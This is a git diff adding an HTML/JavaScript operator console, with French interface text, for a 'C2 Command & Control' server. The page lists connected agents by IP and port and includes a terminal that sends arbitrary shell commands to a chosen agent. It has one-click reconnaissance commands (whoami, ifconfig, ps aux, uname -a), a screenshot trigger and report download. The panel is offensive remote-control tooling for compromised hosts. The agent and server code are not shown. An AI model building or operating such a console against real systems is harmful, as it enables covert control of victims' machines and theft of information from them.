@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>C2 Command & Control</title>
+    <script src="https://cdn.socket.io/4.5.0/socket.io.min.js"></script>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', 'Courier New', monospace;
+            background: linear-gradient(135deg, #0a0e27 0%, #1a1f3a 100%);
+            color: #00ff00;
+            min-height: 100vh;
+        }
+        
+        .container {
+            max-width: 1600px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        /* Header */
+        .header {
+            background: rgba(0,0,0,0.5);
+            padding: 15px 20px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            backdrop-filter: blur(10px);
+            border-bottom: 2px solid #00ff00;
+        }
+        
+        .header h1 {
+            font-size: 28px;
+            display: inline-block;
+            text-shadow: 0 0 10px #00ff00;
+        }
+        
+        .header .status {
+            float: right;
+            padding: 8px 15px;
+            background: #1a1f3a;
+            border-radius: 20px;
+        }
+        
+        /* Agents Panel */
+        .agents-panel {
+            background: rgba(26, 31, 58, 0.9);
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 20px;
+            backdrop-filter: blur(5px);
+        }
+        
+        .agents-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr));
+            gap: 15px;
+            margin-top: 15px;
+        }
+        
+        .agent-card {
+            background: #0f1322;
+            border: 1px solid #00ff00;
+            border-radius: 8px;
+            padding: 15px;
+            cursor: pointer;
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .agent-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 5px 20px rgba(0,255,0,0.3);
+        }
+        
+        .agent-card.selected {
+            background: linear-gradient(135deg, #00ff0022, #00ff0044);
+            border-color: #ff00ff;
+            box-shadow: 0 0 20px rgba(255,0,255,0.3);
+        }
+        
+        .agent-id {
+            font-size: 18px;
+            font-weight: bold;
+            color: #00ff00;
+            font-family: monospace;
+        }
+        
+        .agent-ip {
+            font-size: 12px;
+            color: #888;
+            margin-top: 5px;
+        }
+        
+        .agent-time {
+            font-size: 10px;
+            color: #666;
+            margin-top: 10px;
+        }
+        
+        .agent-status {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            width: 10px;
+            height: 10px;
+            background: #00ff00;
+            border-radius: 50%;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(0,255,0,0.7); }
+            70% { box-shadow: 0 0 0 10px rgba(0,255,0,0); }
+            100% { box-shadow: 0 0 0 0 rgba(0,255,0,0); }
+        }
+        
+        /* Terminal */
+        .terminal-panel {
+            background: #000000;
+            border-radius: 10px;
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+        
+        .terminal-header {
+            background: #1a1f3a;
+            padding: 10px 15px;
+            border-bottom: 1px solid #00ff00;
+        }
+        
+        .terminal-title {
+            font-weight: bold;
+            color: #00ff00;
+        }
+        
+        .terminal-content {
+            height: 400px;
+            overflow-y: auto;
+            padding: 15px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            background: #0a0e27;
+        }
+        
+        .command-line {
+            display: flex;
+            gap: 10px;
+            padding: 15px;
+            background: #1a1f3a;
+        }
+        
+        .command-input {
+            flex: 1;
+            background: #0f1322;
+            color: #00ff00;
+            border: 1px solid #00ff00;
+            padding: 12px;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            border-radius: 5px;
+        }
+        
+        .command-input:focus {
+            outline: none;
+            box-shadow: 0 0 10px #00ff00;
+        }
+        
+        button {
+            background: linear-gradient(135deg, #00ff00, #00cc00);
+            color: #000;
+            border: none;
+            padding: 12px 25px;
+            cursor: pointer;
+            font-weight: bold;
+            border-radius: 5px;
+            transition: all 0.3s;
+        }
+        
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0,255,0,0.3);
+        }
+        
+        button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        
+        .log-line {
+            margin: 3px 0;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        
+        .log-command {
+            color: #ffff00;
+        }
+        
+        .log-result {
+            color: #00ff00;
+        }
+        
+        .log-error {
+            color: #ff4444;
+        }
+        
+        .log-info {
+            color: #44aaff;
+        }
+        
+        /* Toolbar */
+        .toolbar {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .toolbar button {
+            background: #1a1f3a;
+            color: #00ff00;
+            border: 1px solid #00ff00;
+        }
+        
+        .toolbar button:hover {
+            background: #00ff00;
+            color: #000;
+        }
+        
+        /* Scrollbar */
+        ::-webkit-scrollbar {
+            width: 8px;
+            height: 8px;
+        }
+        
+        ::-webkit-scrollbar-track {
+            background: #1a1f3a;
+        }
+        
+        ::-webkit-scrollbar-thumb {
+            background: #00ff00;
+            border-radius: 4px;
+        }
+        
+        /* Quick commands */
+        .quick-commands {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 8px;
+            margin-top: 10px;
+        }
+        
+        .quick-cmd {
+            background: #0f1322;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 11px;
+            cursor: pointer;
+            border: 1px solid #00ff00;
+        }
+        
+        .quick-cmd:hover {
+            background: #00ff00;
+            color: #000;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1><i class="fas fa-skull"></i> C2 Command & Control</h1>
+            <div class="status">
+                <i class="fas fa-circle" style="color: #00ff00; font-size: 10px;"></i>
+                <span id="status-text">Connected</span>
+            </div>
+        </div>
+        
+        <div class="toolbar">
+            <button onclick="refreshAgents()"><i class="fas fa-sync-alt"></i> Refresh</button>
+            <button onclick="generateReport()"><i class="fas fa-file-alt"></i> Generate Report</button>
+            <button onclick="downloadReport()"><i class="fas fa-download"></i> Download Report</button>
+            <button onclick="clearTerminal()"><i class="fas fa-trash"></i> Clear Terminal</button>
+        </div>
+        
+        <div class="agents-panel">
+            <h3><i class="fas fa-network-wired"></i> Agents Connectés</h3>
+            <div id="agents-list" class="agents-grid">
+                <div>Chargement...</div>
+            </div>
+        </div>
+        
+        <div class="terminal-panel">
+            <div class="terminal-header">
+                <span class="terminal-title"><i class="fas fa-terminal"></i> Terminal - <span id="current-agent">Aucun agent sélectionné</span></span>
+            </div>
+            <div id="terminal" class="terminal-content">
+                <div class="log-line log-info">[+] C2 Web Interface Ready</div>
+                <div class="log-line log-info">[+] Sélectionnez un agent pour commencer</div>
+            </div>
+            <div class="command-line">
+                <input type="text" id="command" class="command-input" placeholder="Enter command..." disabled>
+                <button id="send-btn" disabled><i class="fas fa-paper-plane"></i> Execute</button>
+            </div>
+            <div class="quick-commands" id="quick-commands">
+                <div class="quick-cmd" onclick="quickCommand('whoami')">whoami</div>
+                <div class="quick-cmd" onclick="quickCommand('pwd')">pwd</div>
+                <div class="quick-cmd" onclick="quickCommand('ls -la')">ls -la</div>
+                <div class="quick-cmd" onclick="quickCommand('ifconfig')">ifconfig</div>
+                <div class="quick-cmd" onclick="quickCommand('ps aux')">ps aux</div>
+                <div class="quick-cmd" onclick="quickCommand('uname -a')">uname -a</div>
+                <div class="quick-cmd" onclick="quickCommand('screenshot')">📸 Screenshot</div>
+            </div>
+        </div>
+    </div>
+    
+    <script>
+        var socket = io();
+        var currentAgent = null;
+        var commandHistory = [];
+        
+        socket.on('connect', function() {
+            addLog('[+] Connecté au serveur C2', 'info');
+            refreshAgents();
+            setInterval(refreshAgents, 5000);
+        });
+        
+        socket.on('command_result', function(data) {
+            if (data.success) {
+                addLog(`[+] Commande envoyée`, 'info');
+            } else {
+                addLog(`[-] Erreur: ${data.message}`, 'error');
+            }
+        });
+        
+        function refreshAgents() {
+            $.get('/api/agents', function(agents) {
+                var html = '';
+                if (agents.length === 0) {
+                    html = '<div style="text-align: center; padding: 20px;">Aucun agent connecté</div>';
+                } else {
+                    agents.forEach(function(agent) {
+                        var selected = (currentAgent === agent.id) ? 'selected' : '';
+                        html += `
+                            <div class="agent-card ${selected}" onclick="selectAgent('${agent.id}')">
+                                <div class="agent-status"></div>
+                                <div class="agent-id">${agent.id}</div>
+                                <div class="agent-ip"><i class="fas fa-globe"></i> ${agent.ip}:${agent.port}</div>
+                                <div class="agent-time"><i class="fas fa-clock"></i> Connecté: ${new Date(agent.connected_at).toLocaleTimeString()}</div>
+                                <div class="agent-time"><i class="fas fa-lastfm"></i> Dernière activité: ${new Date(agent.last_seen).toLocaleTimeString()}</div>
+                            </div>
+                        `;
+                    });
+                }
+                $('#agents-list').html(html);
+                $('#status-text').text(agents.length + ' agent(s) connecté(s)');
+            });
+        }
+        
+        function selectAgent(agentId) {
+            currentAgent = agentId;
+            $('#current-agent').text(agentId);
+            $('#command').prop('disabled', false);
+            $('#send-btn').prop('disabled', false);
+            addLog(`[+] Agent ${agentId} sélectionné`, 'info');
+            refreshAgents();
+            loadResults(agentId);
+        }
+        
+        function sendCommand() {
+            var cmd = $('#command').val();
+            if (currentAgent && cmd) {
+                addLog(`<span style="color: #ffff00;">${currentAgent}> ${cmd}</span>`, 'command');
+                commandHistory.push(cmd);
+                
+                $.post('/api/command', {
+                    agent_id: currentAgent,
+                    command: cmd
+                }, function(data) {
+                    if (!data.success) {
+                        addLog(`[-] Erreur: ${data.message}`, 'error');
+                    }
+                });
+                $('#command').val('');
+            }
+        }
+        
+        function quickCommand(cmd) {
+            $('#command').val(cmd);
+            sendCommand();
+        }
+        
+        function loadResults(agentId) {
+            $.get(`/api/results/${agentId}`, function(results) {
+                if (results.length > 0) {
+                    addLog(`[+] ${results.length} résultats chargés pour ${agentId}`, 'info');
+                }
+            });
+        }
+        
+        function generateReport() {
+            addLog('[+] Génération du rapport en cours...', 'info');
+            $.get('/api/report/generate', function(data) {
+                addLog(`[+] Rapport généré: ${data.report}`, 'info');
+            });
+        }
+        
+        function downloadReport() {
+            window.location.href = '/api/report/download';
+            addLog('[+] Téléchargement du rapport...', 'info');
+        }
+        
+        function clearTerminal() {
+            $('#terminal').html('');
+            addLog('[+] Terminal effacé', 'info');
+        }
+        
+        function addLog(message, type) {
+            var terminal = $('#terminal');
+            var time = new Date().toLocaleTimeString();
+            var colorClass = `log-${type}`;
+            terminal.append(`<div class="log-line ${colorClass}">[${time}] ${message}</div>`);
+            terminal.scrollTop(terminal[0].scrollHeight);
+        }
+        
+        $('#send-btn').click(sendCommand);
+        $('#command').keypress(function(e) {
+            if (e.which === 13) sendCommand();
+        });
+        
+        // Alias pour les commandes fréquentes
+        window.whoami = () => quickCommand('whoami');
+        window.ls = () => quickCommand('ls -la');
+        window.pwd = () => quickCommand('pwd');
+        
+        console.log('Alias disponibles: whoami(), ls(), pwd()');
+    </script>
+</body>
+</html>
+
